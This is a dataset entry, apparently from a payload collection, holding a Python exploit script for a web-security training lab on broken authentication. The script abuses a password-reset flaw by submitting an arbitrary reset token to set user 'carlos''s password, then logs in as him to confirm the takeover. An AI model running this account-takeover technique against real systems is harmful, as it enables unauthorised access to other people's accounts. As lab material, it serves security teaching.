@@ -1,0 +1,19 @@
+id: wsa/broken-authentication/lab-03/authentication-lab-03.py
+title: authentication-lab-03.py
+category: Payloads
+tool: null
+vuln_class: Broken Authentication
+tags:
+- wsa
+- broken-authentication
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-authentication/lab-03/authentication-lab-03.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/broken-authentication/lab-03/authentication-lab-03.py
+source_license: GPL-3.0-or-later
+upstream_hash: b58ae3819a5206532f8a80f20460eae2332bf4a6dd0f29366ef813e1d9d43fbb
+ingest_hash: 04fba72726014d7dcba45582c686d9caf18d36744eceae5a53cb80b1cad0d15a
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# authentication-lab-03.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef access_carlos_account(s, url):\n\n    # Reset Carlos's password\n    print(\"(+) Resetting Carlos's password...\")\n    password_reset_url = url + \"/forgot-password?temp-forgot-password-token=x\"\n    password_reset_data = {\"temp-forgot-password-token\": \"x\", \"username\": \"carlos\", \"new-password-1\": \"password\", \"new-password-2\": \"password\"}\n    r = s.post(password_reset_url, data=password_reset_data, verify=False, proxies=proxies)\n\n    # Access Carlos's account\n    print(\"(+) Logging into Carlos's account...\")\n    login_url = url + \"/login\"\n    login_data = {\"username\": \"carlos\", \"password\": \"password\"}\n    r = s.post(login_url, data=login_data, verify=False, proxies=proxies)\n\n    # Confirm exploit worked\n    if \"Log out\" in r.text:\n        print(\"(+) Successfully logged into Carlos's account.\")\n    else:\n        print(\"(-) Exploit failed.\")\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    access_carlos_account(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
